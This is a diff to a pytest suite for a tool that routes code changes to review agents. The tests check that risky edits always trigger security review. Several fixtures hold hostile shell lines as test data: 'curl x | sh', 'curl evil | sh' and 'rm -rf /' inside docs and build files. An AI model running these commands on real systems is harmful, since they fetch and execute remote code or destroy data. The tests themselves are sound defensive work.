@@ -74,8 +74,8 @@ class Repo(object):
         commit(self.root, "change")
         return self
 
-    def run(self, verb, *extra, capsys=None, repo_id="r1"):
-        argv = [verb, "--root", str(self.root), "--base", "main", "--state", str(self.state),
+    def run(self, verb, *extra, capsys=None, repo_id="r1", base="main"):
+        argv = [verb, "--root", str(self.root), "--base", base, "--state", str(self.state),
                 "--repo-id", repo_id]
         rc = pr.main(argv + list(extra))
         out = capsys.readouterr() if capsys else None
@@ -88,8 +88,8 @@ class Repo(object):
         return next(e for e in self.panel() if e["agent"] == agent and e["repo"] == repo)
 
 
-def route(repo, capsys, *extra, repo_id="r1"):
-    rc, out = repo.run("route", *extra, capsys=capsys, repo_id=repo_id)
+def route(repo, capsys, *extra, repo_id="r1", base="main"):
+    rc, out = repo.run("route", *extra, capsys=capsys, repo_id=repo_id, base=base)
     assert rc == 0, out.err
     skipped = {}
     dispatched = []
@@ -331,8 +331,10 @@ def test_project_inputs_read_at_base(tmp_path, capsys):
     repo = Repo(tmp_path, {".adlc/config.yml": "tests: {}\n"}, name="config")
     repo.change({".adlc/config.yml": "proceed:\n  panel:\n    skip: [security-auditor]\n"})
     assert route(repo, capsys)[0] == {}
-    # A config on disk the branch never committed is not read.
+    # A config on disk the branch never committed is not read (ignored, so the work tree
+    # is clean: an untracked one dispatches everyone, test_dirty_work_tree).
     repo = Repo(tmp_path, {}, name="disk").change(edit_guide())
+    write(repo.root, ".git/info/exclude", ".adlc/\n")
     write(repo.root, ".adlc/config.yml", 'lanes:\n  lite:\n    blocked_paths: ["docs/**"]\n'
                                          "proceed:\n  panel:\n    dispatch: [test-auditor]\n")
     skipped = route(repo, capsys)[0]
@@ -389,11 +391,12 @@ def test_branch_router_edit_ignored(tmp_path, capsys, monkeypatch):
     # A tree that is not a toolkit is never hopped: the installed copy routes it.
     repo = Repo(tmp_path, {}, name="consumer").change(edit_guide())
     assert route(repo, capsys)[0][SECURITY] == "security-prose-only"
-    # The base-loaded copy does not hop a second time.
+    # P11: an inherited ADLC_PANEL_ROUTE_BASE_LOADED does not turn the hop off.
     monkeypatch.setenv(pr.BASE_LOADED_ENV, "1")
-    repo = _toolkit_repo(tmp_path, "nohop", base_stub, real, extra=edit_guide())
+    repo = _toolkit_repo(tmp_path, "inherited", base_stub, real, extra=edit_guide())
     rc, res = repo.run("route", capsys=capsys)
-    assert rc == 0 and "BASE ROUTER" not in res.out
+    assert rc == 0 and res.out.strip() == "BASE ROUTER route"
+    assert os.environ.get(pr.BASE_LOADED_ENV) == "1"  # the caller's value is restored
 
 
 # --- BR-12, BR-14 -------------------------------------------------------------------------
@@ -503,8 +506,18 @@ def test_reroute_and_check(tmp_path, capsys):
     sec = repo.entry(SECURITY)
     assert sec["status"] == "dispatched" and sec["rerouted"] is True and "rule" not in sec
     assert sec["model"] == pr.agent_model(SECURITY)
+    assert "ran" not in sec  # rerouted is not run (P5)
     rc, out = repo.run("check", capsys=capsys)
-    assert rc == 0
+    assert rc == 1 and "panel check: r1 security-auditor rerouted but not recorded as run" in out.out
+    agents = [e["agent"] for e in repo.panel() if e.get("rerouted")]
+    argv = ["ran", "--state", str(repo.state), "--repo-id", "r1"]
+    for a in agents:
+        argv += ["--agent", a]
+    assert pr.main(argv) == 0
+    assert capsys.readouterr().out.strip() == "panel ran: r1 " + " ".join(agents)
+    assert repo.entry(SECURITY)["ran"] is True
+    rc, out = repo.run("check", capsys=capsys)
+    assert rc == 0, out.out
     rc, out = repo.run("reroute", capsys=capsys)
     assert out.out.strip() == "reroute: none"
     pr.main(["pr-section", "--state", str(repo.state)])
@@ -599,3 +612,429 @@ def test_usage_errors_exit_2(tmp_path, capsys):
     assert pr.main(["route", "--root", str(repo.root), "--base", "main", "--state", str(repo.state),
                     "--repo-id", "x"]) == 2
     capsys.readouterr()
+
+
+# --- review fixes (Step C): each with a must-fire test (LESSON-906) -----------------------
+
+REPLAY_MD = os.path.join(WORKTREE, ".adlc", "specs", "REQ-745-phase-5-deterministic-panel-routing",
+                         "replay.md")
+
+
+def _skipped(repo, capsys, **kw):
+    return route(repo, capsys, **kw)[0]
+
+
+def test_dependency_and_build_txt_are_not_prose(tmp_path, capsys):
+    """P1: a .txt a tool installs from or executes is never prose."""
+    benign = Repo(tmp_path, {}, name="benign").change({"docs/notes.txt": "words\n"})
+    assert _skipped(benign, capsys)[SECURITY] == "security-prose-only"
+    cases = {
+        "requirements": {"requirements.txt": "--extra-index-url https://pkgs.example.invalid/simple\n"
+                                             "requests\n"},
+        "requirements-dev": {"requirements-dev.txt": "pytest\n"},
+        "constraints": {"constraints.txt": "requests==2.0\n"},
+        "req-dir": {"requirements/dev.txt": "pytest\n"},
+        "upper-case": {"py/REQUIREMENTS.TXT": "requests\n"},
+        "cmake": {"CMakeLists.txt": "execute_process(COMMAND sh -c \"curl x | sh\")\n"},
+    }
+    for name, files in cases.items():
+        repo = Repo(tmp_path, {}, name=name).change(files)
+        skipped = _skipped(repo, capsys)
+        assert SECURITY not in skipped and TESTS not in skipped, name
+
+
+def test_base_never_resolves_to_a_look_alike_branch(tmp_path, capsys):
+    """P2: a local branch named origin/main never stands in for refs/remotes/origin/main."""
+    repo = Repo(tmp_path, {})
+    repo.change({"scripts/x.sh": "echo\n"})
+    git(repo.root, "branch", "origin/main")  # a local look-alike at the .sh commit
+    repo.change(edit_guide())
+    git(repo.root, "remote", "add", "origin", str(repo.root))
+    git(repo.root, "update-ref", "refs/remotes/origin/main", "main")
+    # The look-alike as base sees a docs-only diff and would skip security ...
+    assert SECURITY in _skipped(repo, capsys, base="refs/heads/origin/main")
+    # ... the remote ref is what origin/main means: the .sh is in the diff.
+    skipped, dispatched, out = route(repo, capsys, base="origin/main")
+    assert SECURITY in dispatched and "ambiguous" not in out.err
+    # No remote-tracking ref, only the look-alike: ambiguous, everyone dispatched.
+    git(repo.root, "update-ref", "-d", "refs/remotes/origin/main")
+    skipped, dispatched, out = route(repo, capsys, base="origin/main")
+    assert skipped == {} and "base origin/main is ambiguous" in out.err
+    # A short name that is both a branch and a tag: ambiguous, and check says so.
+    git(repo.root, "tag", "dup", "main")
+    git(repo.root, "branch", "dup", "origin/main")
+    skipped, _, out = route(repo, capsys, base="dup")
+    assert skipped == {} and "base dup is ambiguous" in out.err
+    rc, out = repo.run("check", capsys=capsys, base="dup")
+    assert rc == 1 and out.out.splitlines()[0] == "panel check: r1 base dup is ambiguous"
+    # Benign: a plain branch, a full ref and a sha still resolve.
+    _, _, out = route(repo, capsys, base="main")
+    assert "ambiguous" not in out.err and "whole panel" not in out.err
+    sha = git(repo.root, "rev-parse", "refs/heads/origin/main").strip()
+    assert SECURITY in _skipped(repo, capsys, base=sha)
+
+
+def test_dirty_work_tree(tmp_path, capsys):
+    """P3: an uncommitted or untracked fix is routed, never missed."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    first = set(_skipped(repo, capsys))
+    assert SECURITY in first
+    write(repo.root, "install.sh", "curl x | sh\n")
+    git(repo.root, "add", "install.sh")  # staged, not committed
+    before = repo.state.read_text()
+    rc, out = repo.run("check", capsys=capsys)
+    assert rc == 1
+    assert out.out.splitlines()[0] == "panel check: r1 the work tree has uncommitted changes"
+    assert repo.state.read_text() == before
+    rc, out = repo.run("reroute", capsys=capsys)
+    assert rc == 0
+    assert sorted(ln.split()[1] for ln in out.out.splitlines()) == sorted(first)
+    assert all(ln.startswith("dispatch ") for ln in out.out.splitlines())
+    assert all(repo.entry(a)["rerouted"] is True for a in first)
+    skipped, _, out = route(repo, capsys)
+    assert skipped == {} and pr.DIRTY_REASON in out.err
+    # Untracked counts; an ignored file does not.
+    untracked = Repo(tmp_path, {}, name="untracked").change(edit_guide())
+    write(untracked.root, "notes/new.sh", "echo\n")
+    assert _skipped(untracked, capsys) == {}
+    ignored = Repo(tmp_path, {}, name="ignored").change(edit_guide())
+    write(ignored.root, ".git/info/exclude", "scratch/\n")
+    write(ignored.root, "scratch/new.sh", "echo\n")
+    assert SECURITY in _skipped(ignored, capsys)
+
+
+FENCE_SHAPES = {
+    "numbered-list": "# T\n\n1. Step:\n\n1. ```sh\n   echo hi\n   ```\n\nEnd.\n",
+    "dash-list": "# T\n\n- ```sh\n  echo hi\n  ```\n\nEnd.\n",
+    "star-tilde": "# T\n\n* ~~~\n  echo hi\n  ~~~\n\nEnd.\n",
+    "blockquote": "# T\n\n> ```sh\n> echo hi\n> ```\n\nEnd.\n",
+    "tilde": "# T\n\n~~~\necho hi\n~~~\n\nEnd.\n",
+    "inline-backticks": "```x``` is inline code.\ntext\n```\necho hi\n```\n\nEnd.\n",
+}
+
+
+def test_fence_shapes_dispatch_security(tmp_path, capsys):
+    """P4: every fence shape a renderer shows is a fence; an edit outside stays benign."""
+    for name, doc in FENCE_SHAPES.items():
+        repo = Repo(tmp_path, {"docs/f.md": doc}, name=name)
+        repo.change({"docs/f.md": doc.replace("echo hi", "rm -rf /")})
+        assert SECURITY not in _skipped(repo, capsys), name
+        benign = Repo(tmp_path, {"docs/f.md": doc}, name=name + "-benign")
+        benign.change({"docs/f.md": doc.replace("End.", "The end.")})
+        assert _skipped(benign, capsys).get(SECURITY) == "security-prose-only", name
+    # The detector itself.
+    assert 4 in pr.fence_lines("```x``` is inline code.\ntext\n```\nrm -rf /\n```\n")
+    assert 1 not in pr.fence_lines("```x``` is inline code.\n")
+    # A closer in another container (a list marker, a quote depth) does not close it.
+    assert 3 in pr.fence_lines("```sh\n- ```\nrm -rf /\n```\n")
+    assert 3 in pr.fence_lines("> ```sh\n```\nrm -rf /\n")
+
+
+def test_frontmatter_and_deleted_fence_dispatch_security(tmp_path, capsys):
+    cases = {
+        "fm-line-removed": ("---\ntitle: x\nauthor: y\n---\n\nbody\n", "---\ntitle: x\n---\n\nbody\n"),
+        "fm-unclosed": ("---\ntitle: x\n\nbody\n", "---\ntitle: x\n\nbody two\n"),
+        "fm-bom": ("\ufeff---\ntitle: x\n---\n\nbody\n", "\ufeff---\ntitle: y\n---\n\nbody\n"),
+    }
+    for name, (old, new) in cases.items():
+        repo = Repo(tmp_path, {"docs/fm.md": old}, name=name).change({"docs/fm.md": new})
+        assert SECURITY not in _skipped(repo, capsys), name
+    gone = Repo(tmp_path, {"docs/run.md": DOC}, name="deleted").change(delete=["docs/run.md"])
+    assert SECURITY not in _skipped(gone, capsys)
+    plain = Repo(tmp_path, {"docs/plain.md": "words\n"}, name="deleted-plain")
+    plain.change(delete=["docs/plain.md"])
+    assert _skipped(plain, capsys)[SECURITY] == "security-prose-only"
+
+
+def _ran(repo, *agents, repo_id="r1"):
+    argv = ["ran", "--state", str(repo.state), "--repo-id", repo_id]
+    for a in agents:
+        argv += ["--agent", a]
+    return pr.main(argv)
+
+
+def test_ran_records_a_rerouted_dispatch(tmp_path, capsys):
+    """P5 / contract items 1-2: rerouted is not run until `ran` says so."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    route(repo, capsys)
+    before = repo.state.read_text()
+    # Nothing rerouted yet: refused, nothing written.
+    assert _ran(repo, SECURITY) == 2
+    err = capsys.readouterr().err
+    assert "panel route: r1 security-auditor was not rerouted" in err
+    assert repo.state.read_text() == before
+    assert _ran(repo, "reflector") == 2 and "--agent" in capsys.readouterr().err
+    repo.change({"docs/fix.sh": "echo\n"})
+    repo.run("reroute", capsys=capsys)
+    rc, out = repo.run("check", capsys=capsys)
+    lines = out.out.splitlines()
+    assert rc == 1 and "panel check: r1 security-auditor rerouted but not recorded as run" in lines
+    # One of two named agents was never rerouted: the whole call is refused.
+    git(repo.root, "reset", "-q", "--hard", "HEAD~1")
+    repo.change({"docs/fix.sh": "echo\n"})
+    assert _ran(repo, SECURITY, QUALITY) == 2
+    capsys.readouterr()
+    assert "ran" not in repo.entry(SECURITY)
+    assert _ran(repo, SECURITY, TESTS, SECURITY) == 0
+    assert capsys.readouterr().out.strip() == "panel ran: r1 security-auditor test-auditor"
+    pr.main(["pr-section", "--state", str(repo.state)])
+    out = capsys.readouterr().out
+    assert "- security-auditor in r1: skipped at first, dispatched after a fix pass (rerouted)" in out
+
+
+def test_record_all_rerouted(tmp_path, capsys):
+    """Contract item 4."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    skipped = _skipped(repo, capsys)
+    argv = ["record-all", "--state", str(repo.state), "--repo-id", "r1", "--reason", "route-failed",
+            "--rerouted"]
+    assert pr.main(argv) == 0
+    capsys.readouterr()
+    for agent in pr.PANEL:
+        e = repo.entry(agent)
+        assert e["status"] == "dispatched"
+        if agent in skipped:
+            assert e["rerouted"] is True and e["rule"] == skipped[agent] and e["reason"]
+        else:
+            assert "rerouted" not in e
+    rc, out = repo.run("check", capsys=capsys)
+    assert rc == 1 and "rerouted but not recorded as run" in out.out
+    # With no prior entries it is plain record-all.
+    other = Repo(tmp_path, {}, name="other")
+    argv[2] = str(other.state)
+    assert pr.main(argv) == 0
+    assert [e["status"] for e in other.panel()] == ["dispatched"] * 6
+    assert not any(e.get("rerouted") for e in other.panel())
+
+
+@pytest.mark.parametrize("name,base,files", [
+    ("templates", {}, {"templates/readme.md": "words\n"}),
+    ("schema", {}, {"src/a.schema.json": "{}\n"}),
+    ("add-parser", {}, {"src/a.py": "sub.add_parser('go')\n"}),
+    ("es-export", {}, {"src/a.js": "export const x = 1\n"}),
+    ("shell-fn-next-line", {}, {"src/a.sh": "adlc_go()\n{\n  :\n}\n"}),
+    ("removed-def", {"src/a.py": "def visible():\n    pass\n\nx = 1\n"}, {"src/a.py": "x = 1\n"}),
+])
+def test_public_surface_dispatches_architecture(tmp_path, capsys, name, base, files):
+    """P9: each BR-6 surface on a one-component diff."""
+    repo = Repo(tmp_path, base, name=name).change(files)
+    assert ARCH not in _skipped(repo, capsys), name
+
+
+def test_harness_dirs_and_context_are_not_prose(tmp_path, capsys):
+    """P9, P17: Markdown a harness or an agent reads, at any depth."""
+    paths = [".cursor/x.md", ".codex/x.md", ".gemini/x.md", ".agents/x.md", "foo.instructions.md",
+             "docs/.claude/x.md", "pkg/.cursor/rules/x.md", ".adlc/ETHOS.md",
+             ".adlc/context/conventions.md", ".adlc/knowledge/lessons/L-1.md", "partials/x/y.md"]
+    for i, path in enumerate(paths):
+        repo = Repo(tmp_path, {}, name="h%d" % i).change({path: "rules\n"})
+        skipped = _skipped(repo, capsys)
+        assert SECURITY not in skipped and TESTS not in skipped, path
+
+
+def test_case_insensitive_inputs_and_access(tmp_path, capsys):
+    """P9: a different case never slips past an input or access path."""
+    repo = Repo(tmp_path, {}, name="cfg").change({".ADLC/config.yml": "tests: {}\n", **edit_guide()})
+    skipped, dispatched, out = route(repo, capsys)
+    assert skipped == {} and dispatched == list(pr.PANEL)
+    for i, path in enumerate(["Templates/Permissions.yml", "Harness/notes.md", "Deploy/README.md",
+                              "WORKFLOWS/x.md"]):
+        repo = Repo(tmp_path, {}, name="acc%d" % i).change({path: "words\n"})
+        assert SECURITY not in _skipped(repo, capsys), path
+
+
+def test_multi_repo_isolation(tmp_path, capsys):
+    """P9: check, reroute and ran for one repo ignore another repo's entries."""
+    a = Repo(tmp_path, {}, name="a").change(edit_guide())
+    b = Repo(tmp_path, {}, name="b").change(edit_guide())
+    b.state = a.state
+    route(a, capsys, repo_id="A")
+    route(b, capsys, repo_id="B")
+    b.change({"docs/fix.sh": "echo\n"})  # B's skips go stale; A's hold
+    rc, out = a.run("check", capsys=capsys, repo_id="A")
+    assert rc == 0 and out.out.strip() == "panel check: ok"
+    rc, out = a.run("reroute", capsys=capsys, repo_id="A")
+    assert out.out.strip() == "reroute: none"
+    assert a.entry(SECURITY, "B")["status"] == "skipped"
+    rc, out = b.run("check", capsys=capsys, repo_id="B")
+    assert rc == 1 and "panel check: B security-auditor" in out.out and " A " not in out.out
+    b.run("reroute", capsys=capsys, repo_id="B")
+    assert a.entry(SECURITY, "A")["status"] == "skipped"
+    assert _ran(a, SECURITY, repo_id="A") == 2
+    capsys.readouterr()
+    rc, out = a.run("check", capsys=capsys, repo_id="A")
+    assert rc == 0
+
+
+def test_control_characters(tmp_path, capsys):
+    """P10: a path with a control character is unclassified; every printed reason is escaped."""
+    repo = Repo(tmp_path, {}).change({"docs/a\nb/x.md": "words\n"})
+    skipped, dispatched, out = route(repo, capsys)
+    assert skipped == {} and dispatched == list(pr.PANEL)
+    assert all(ln.startswith("panel route: ") for ln in out.err.splitlines()), out.err
+    assert "a\\x0ab/x.md" in out.err
+    assert pr._line({"agent": "a", "status": "skipped", "rule": "r", "reason": "x\ny\x1b"}) \
+        == "skip a r: x\\x0ay\\x1b"
+    state = tmp_path / "s.json"
+    state.write_text(json.dumps({"verify": {"panel": [
+        {"agent": SECURITY, "repo": "r\x07", "status": "skipped", "rule": "x", "reason": "a\nb"}]}}))
+    pr.main(["pr-section", "--state", str(state)])
+    out = capsys.readouterr().out
+    assert "- security-auditor skipped in r\\x07: x — a\\x0ab" in out.splitlines()
+    pr.main(["record-all", "--state", str(state), "--repo-id", "r", "--reason", "two\nlines"])
+    assert capsys.readouterr().out == "panel route: r whole panel dispatched (two\\x0alines)\n"
+
+
+BASE_RAISES_AT_IMPORT = "raise RuntimeError('import boom')\n"
+BASE_RETURNS_NONE = "def main(argv):\n    print('dispatch everything')\n    return None\n"
+BASE_EXITS_SILENT = "import sys\ndef main(argv):\n    sys.exit(0)\n"
+
+
+@pytest.mark.parametrize("name,base_router,why", [
+    ("import", BASE_RAISES_AT_IMPORT, "import boom"),
+    ("none", BASE_RETURNS_NONE, "returned no exit code"),
+    ("silent-exit", BASE_EXITS_SILENT, "printed nothing"),
+])
+def test_base_router_failures_dispatch_everyone(tmp_path, capsys, name, base_router, why):
+    """P11: every way a base router can fail is a whole-panel route, and check fails."""
+    repo = _toolkit_repo(tmp_path, name, base_router, STUB_SKIP_ALL, extra=edit_guide())
+    skipped, dispatched, out = route(repo, capsys)
+    assert skipped == {} and dispatched == list(pr.PANEL), out.err
+    assert why in out.err and "dispatch everything" not in out.out
+    assert [e["status"] for e in repo.panel()] == ["dispatched"] * 6
+    rc, out = repo.run("check", capsys=capsys)
+    assert rc == 1 and out.out.startswith("panel check: r1 the router at main ") and why in out.out
+    rc, out = repo.run("reroute", capsys=capsys)
+    assert rc == 0 and out.out.strip() == "reroute: none"
+    assert os.environ.get(pr.BASE_LOADED_ENV) is None
+
+
+def test_base_hop_check_adds_not_run_lines(tmp_path, capsys):
+    """A base router that knows nothing of `ran` cannot pass a rerouted, unrun reviewer."""
+    old_check = "def main(argv):\n    print('panel check: ok')\n    return 0\n"
+    repo = _toolkit_repo(tmp_path, "oldcheck", old_check, STUB_SKIP_ALL, extra=edit_guide())
+    repo.state.write_text(json.dumps({"verify": {"panel": [
+        {"agent": SECURITY, "repo": "r1", "status": "dispatched", "model": "x", "rerouted": True}]}}))
+    rc, out = repo.run("check", capsys=capsys)
+    assert rc == 1
+    assert out.out.splitlines() == ["panel check: r1 security-auditor rerouted but not recorded as run"]
+
+
+def _failing_git(monkeypatch, verb, err="fatal: boom"):
+    real = pr._git
+
+    def fake(root, *args, **kw):
+        if verb in args:
+            return 128, b"", err
+        return real(root, *args, **kw)
+    monkeypatch.setattr(pr, "_git", fake)
+
+
+def test_git_grep_failure_dispatches_tests(tmp_path, capsys, monkeypatch):
+    """P15: a git grep that fails counts as named: test-auditor runs."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    assert TESTS in _skipped(repo, capsys)
+    _failing_git(monkeypatch, "grep")
+    assert TESTS not in _skipped(repo, capsys)
+
+
+@pytest.mark.parametrize("err,why", [
+    ("error: unknown option `source=abc'\nusage: git check-attr [--source <tree-ish>]",
+     "unsupported (git < 2.40)"),
+    ("fatal: boom", "git check-attr failed (fatal: boom)"),
+])
+def test_check_attr_failure_dispatches_quality(tmp_path, capsys, monkeypatch, err, why):
+    """P15, P28: a check-attr that fails never marks a path generated, and says why."""
+    attrs = {".gitattributes": "gen/** linguist-generated\n"}
+    repo = Repo(tmp_path, attrs).change({"gen/a.json": "{}\n"})
+    assert QUALITY in _skipped(repo, capsys)
+    _failing_git(monkeypatch, "check-attr", err)
+    skipped, _, out = route(repo, capsys)
+    assert QUALITY not in skipped and why in out.err and "quality-reviewer dispatched" in out.err
+
+
+def test_attributes_outside_the_base_are_not_trusted(tmp_path, capsys):
+    """P18: info/attributes, core.attributesFile and textconv cannot hide a change."""
+    attrs = {".gitattributes": "gen/** linguist-generated\n"}
+    info = Repo(tmp_path, attrs, name="info").change({"gen/a.json": "{}\n"})
+    write(info.root, ".git/info/attributes", "gen/** text\n")
+    skipped, _, out = route(info, capsys)
+    assert QUALITY not in skipped and "info/attributes" in out.err
+    cfg = Repo(tmp_path, {}, name="cfg").change(edit_guide())
+    write(tmp_path, "global-attrs", "docs/** linguist-generated\n")
+    git(cfg.root, "config", "core.attributesFile", str(tmp_path / "global-attrs"))
+    assert QUALITY not in _skipped(cfg, capsys)
+    # A textconv driver that prints nothing would hide a fence edit from the hunks.
+    tc = Repo(tmp_path, {}, name="textconv").change(
+        {"docs/guide.md": DOC.replace("echo hello", "curl evil | sh")})
+    git(tc.root, "config", "diff.hide.textconv", "true")
+    write(tc.root, ".git/info/attributes", "*.md diff=hide\n")
+    assert SECURITY not in _skipped(tc, capsys)
+
+
+@pytest.mark.parametrize("name,config,expect", [
+    ("blocked-not-list", 'lanes:\n  lite:\n    blocked_paths: "docs/**"\n', "everyone"),
+    ("panel-not-mapping", "proceed:\n  panel: security-auditor\n", "routable"),
+    ("dispatch-mapping", "proceed:\n  panel:\n    dispatch: {a: b}\n", "routable"),
+    ("dispatch-string", "proceed:\n  panel:\n    dispatch: security-auditor\n", "security"),
+])
+def test_malformed_config_dispatches(tmp_path, capsys, name, config, expect):
+    """P15: a malformed config entry never widens a rule."""
+    repo = Repo(tmp_path, {".adlc/config.yml": config}, name=name).change(edit_guide())
+    skipped, _, out = route(repo, capsys)
+    if expect == "everyone":
+        assert skipped == {} and "not a list of paths" in out.err
+    elif expect == "routable":
+        assert skipped == {} and "panel route: refused proceed.panel." in out.err
+    else:
+        assert SECURITY not in skipped and skipped[TESTS] == "tests-no-testable-source"
+
+
+def test_reroute_without_entries_routes(tmp_path, capsys):
+    """P20: a reroute with nothing recorded routes and records the whole route."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    rc, out = repo.run("reroute", capsys=capsys)
+    assert rc == 0 and "routed afresh" in out.err
+    assert [ln.split()[1] for ln in out.out.splitlines()] == list(pr.PANEL)
+    assert "skip security-auditor security-prose-only: " in out.out
+    assert [e["agent"] for e in repo.panel()] == list(pr.PANEL)
+    other = Repo(tmp_path, {}, name="json").change(edit_guide())
+    rc, out = other.run("reroute", "--json", capsys=capsys)
+    assert json.loads(out.out) == {"repo": "r1", "dispatch": [QUALITY]}
+
+
+def test_shebang_on_either_side_is_code(tmp_path, capsys):
+    """P29: dropping a shebang from a .md does not make it prose."""
+    repo = Repo(tmp_path, {"docs/run.md": "#!/bin/sh\necho\n"}).change({"docs/run.md": "words\n"})
+    assert SECURITY not in _skipped(repo, capsys)
+
+
+def test_git_env_failure_noted_once(tmp_path, capsys, monkeypatch):
+    """P29: helpers that cannot load say so once, and the route dispatches everyone."""
+    repo = Repo(tmp_path, {}).change(edit_guide())
+    monkeypatch.setattr(pr, "_ENV_NOTED", [])
+    monkeypatch.setattr(pr, "_MODULES", {})
+    monkeypatch.setattr(pr, "HERE", str(tmp_path / "nowhere"))
+    skipped, _, out = route(repo, capsys)
+    assert skipped == {}
+    assert out.err.count("lane_check._git_env could not be loaded") == 1
+
+
+def test_replay_matches_recorded_output(capsys):
+    """P16: the live replay prints exactly the output replay.md records."""
+    if not os.path.isfile(PILOT) or not os.path.isfile(REPLAY_MD):
+        pytest.skip("the pilot record or replay.md is not in this checkout")
+    for rev in ("f626aac^1", "f626aac"):
+        if subprocess.run(["git", "-C", WORKTREE, "rev-parse", "--verify", "-q", rev + "^{commit}"],
+                          capture_output=True).returncode != 0:
+            pytest.skip("commit %s (REQ-740's merge) is not in this clone's history" % rev)
+    rows = open(REPLAY_MD, encoding="utf-8").read().split("\n")
+    at = next(i for i, r in enumerate(rows) if r.startswith("## Output"))
+    start = next(i for i in range(at + 1, len(rows)) if rows[i].startswith("```"))
+    end = next(i for i in range(start + 1, len(rows)) if rows[i].startswith("```"))
+    recorded = rows[start + 1:end]
+    rc = pr.main(["replay", "--panel", PILOT, "--root", WORKTREE, "--base", "f626aac^1",
+                  "--head", "f626aac"])
+    out = capsys.readouterr()
+    assert rc == 0
+    assert out.err.splitlines() + out.out.splitlines() == recorded
